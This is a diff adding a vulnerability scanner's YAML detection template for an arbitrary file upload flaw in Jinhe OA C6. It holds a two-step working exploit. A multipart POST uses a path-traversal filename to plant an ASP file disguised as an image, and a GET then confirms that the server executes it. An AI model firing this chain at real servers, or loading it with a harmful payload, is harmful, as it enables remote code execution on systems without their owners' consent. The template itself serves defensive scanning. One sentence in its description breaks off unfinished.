@@ -1,0 +1,73 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3192
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /C6/Control/UploadFileEditorSave.aspx?filename=\....\....\C6\tssvrfy1.asp
+    Headers: 'Content-Type: multipart/form-data; boundary=TssBoundary7361'
+    PostData: "--TssBoundary7361\r\nContent-Disposition: form-data; name=\"file\"; filename=\"tssvrfy1.jpg\"\r\nContent-Type: image/png\r\n\r\n<% response.write(\"tsstest123\") %>\r\n--TssBoundary7361--\r\n"
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /C6/tssvrfy1.asp
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金和OA C6 UploadFileEditorSave存在任意文件上传漏洞
+    Description: "金和OA协同办公管理系统C6软件共有20多个应用模块，160多个应用子模块，涉及的企业管理业务包括协同办公管理、人力资源管理、项目管理、客户关系管理、企业目标管理、费用管理等多个业务范围，从功能型的协同办公平台上升到管理型协同管理平台，并不断的更新完善，全面支撑企业发展,提供专业oa,oa系统,oa办公系统,办公自动化软件,协同办公管理系统.支持oa办公自动化系统免费在线试用。金和OA C6 UploadFileEditorSave存在任意文件上传漏洞。\n按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：原文请求与回读路径：filename 查询参数（\\....\\....\\C6\\<名>.asp，.... 为穿越混淆写法）控制保存位置与文件名，GET /C6/8tlj8jsoj2.asp 回显 111*111 的执行结果；本模板上传 content 为 <% response.write(111*111) %>，回读正文含 12321 即 ASP 执行证据（已去掉原文中自删除语句）。（生成期修补：计算式标记 12321 统一改为字面标记 \n响应特征随版本/部署变化时漏报；命中后建议人工复核确认。"
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: app.name="金和 OA" - 登录页面
+  en:
+    Name: Jinhe OA Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: Jinhe OA
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/tzx1g60rl7t7ktpw
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
